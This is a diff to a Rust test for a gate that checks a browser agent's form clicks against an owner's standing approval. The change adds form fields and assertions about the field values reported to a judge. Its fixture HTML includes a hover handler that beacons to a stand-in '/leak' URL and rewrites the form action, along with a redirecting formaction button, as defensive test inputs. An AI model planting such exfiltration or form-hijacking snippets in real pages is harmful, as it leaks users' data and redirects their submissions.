@@ -429,7 +429,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     let long = "x".repeat(101);
     let clipped = format!("{}…", &long[..99]);
     let html = format!(
-        r#"<form method="post">Refundable until one week before arrival<button><span>Save</span></button><button formaction="https://elsewhere.example">Redirect</button></form>
+        r#"<form method="post">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button><span>Save</span></button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form><button><label for="other">Label</label></button></form><button id="other">Other</button>
         <form><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'">Hover</button></form>
         <script>customElements.define('x-terms', class extends HTMLElement {{ static formAssociated = true }})</script>
@@ -451,9 +451,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     }
     let note=json!({"agent":AGENT,"author":"owner","citation":"cht_policy/msg_approve","page":"https://shop.example/review","text":text}).to_string();
     let revision = crate::gate::rules::revision(&note);
-    let folder = state.join("gatekeeper/standing");
-    std::fs::create_dir(&folder).unwrap();
-    crate::state::write_private(&folder.join(&revision), note.as_bytes()).unwrap();
+    crate::gate::fake::pin_decision(&state, &revision, &note);
     let page = host
         .agent(
             "open",
@@ -514,6 +512,16 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         if use_original && name == "Save" {
             result.unwrap();
             assert_eq!(audit["gate"]["standing"], revision);
+            let fields = judge.last_action()["fields"].to_string();
+            assert!(
+                fields.contains("Deadline") && fields.contains("empty"),
+                "{fields}"
+            );
+            assert!(
+                fields.contains("Strict") && fields.contains("strict"),
+                "{fields}"
+            );
+            assert!(!fields.contains('7'), "{fields}");
         } else {
             assert_eq!(result.unwrap_err().code, "confirm_stale");
         }
